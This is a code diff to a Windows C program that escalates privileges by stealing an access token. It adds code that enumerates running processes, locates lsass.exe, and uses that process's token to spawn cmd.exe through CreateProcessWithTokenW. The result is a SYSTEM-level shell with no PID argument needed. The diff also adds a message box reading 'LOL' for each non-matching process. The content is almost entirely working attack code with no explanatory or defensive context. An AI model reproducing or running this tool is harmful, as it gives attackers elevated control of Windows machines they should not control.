@@ -1,6 +1,8 @@
 #include <Windows.h>
 #include <tchar.h>
 #include <winnt.h>
+#include <stdio.h>
+#include <psapi.h>
 
 BOOL EnableWindowsPrivilege(WCHAR *Privilege)
 {
@@ -81,7 +83,8 @@ HANDLE GetAccessToken(DWORD pid)
 
 int main(int argc, WCHAR **argv)
 {
-	DWORD LastError;
+#undef main
+	DWORD LastError, pid = 0;
 
 	if (!IsElevated())
 	{
@@ -89,16 +92,51 @@ int main(int argc, WCHAR **argv)
 		return 1;
 	}
 
-	/* Argument Check */
-	if (argc < 2)
+	// Get the list of process identifiers.
+	DWORD aProcesses[1024], cbNeeded, cProcesses;
+	unsigned int i;
+
+	if (!EnumProcesses(aProcesses, sizeof(aProcesses), &cbNeeded))
 	{
-		wprintf(L"Usage: %ls <PID>\n", argv[0]);
 		return 1;
 	}
 
+	// Calculate how many process identifiers were returned.
+	cProcesses = cbNeeded / sizeof(DWORD);
+
+	char lsass[] = {"C:\\Windows\\System32\\lsass.exe"};
+	// Print the name and process identifier for each process.
+	for (i = 0; i < cProcesses; i++)
+	{
+		if (aProcesses[i] != 0)
+		{
+			TCHAR szProcessName[MAX_PATH] = TEXT("<unknown>");
+			// Get a handle to the process.
+			HANDLE hProcess = OpenProcess(PROCESS_QUERY_INFORMATION |
+											  PROCESS_VM_READ,
+										  FALSE, aProcesses[i]);
+
+			char exe_path[1028];
+			ZeroMemory(exe_path, 1028);
+			GetModuleFileNameExA(hProcess, 0, exe_path, sizeof(exe_path) - 1);
+
+			if (argc < 2 && strcmp(exe_path, lsass) == 0)
+			{
+				pid = aProcesses[i];
+				break;
+			}
+			else
+				MessageBox(NULL, "LOL", "LOL", NULL);
+		}
+	}
+
+	if (!pid)
+	{
+		MessageBox(NULL, "Can't find good pid to elevate!", "Error", NULL);
+		exit(1);
+	}
+
 	/* Process ID definition */
-	DWORD pid;
-	pid = atoi(argv[1]);
 	if ((pid == NULL) || (pid == 0))
 		return 1;
 
@@ -149,10 +187,10 @@ int main(int argc, WCHAR **argv)
 	BOOL ret;
 
 	HMODULE adbLib = LoadLibrary("advapi32.dll");
-	WCHAR cmdLine[] = L"C:/Windows/System32/cmd.exe";
-	BOOL (*CreateProcessWithTokenWPtr)
+	WCHAR exe[] = L"C:/Windows/System32/cmd.exe";
+	BOOL(*CreateProcessWithTokenWPtr)
 	(HANDLE, DWORD, LPCWSTR, LPWSTR, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION) = GetProcAddress(adbLib, "CreateProcessWithTokenW");
-	ret = (*CreateProcessWithTokenWPtr)(pNewToken, LOGON_NETCREDENTIALS_ONLY, cmdLine, NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
+	ret = (*CreateProcessWithTokenWPtr)(pNewToken, LOGON_NETCREDENTIALS_ONLY, exe, NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
 	//CreateProcessWithTokenW(pNewToken, LOGON_NETCREDENTIALS_ONLY, L"C:\\Windows\\System32\\cmd.exe", NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
 	if (!ret)
 	{
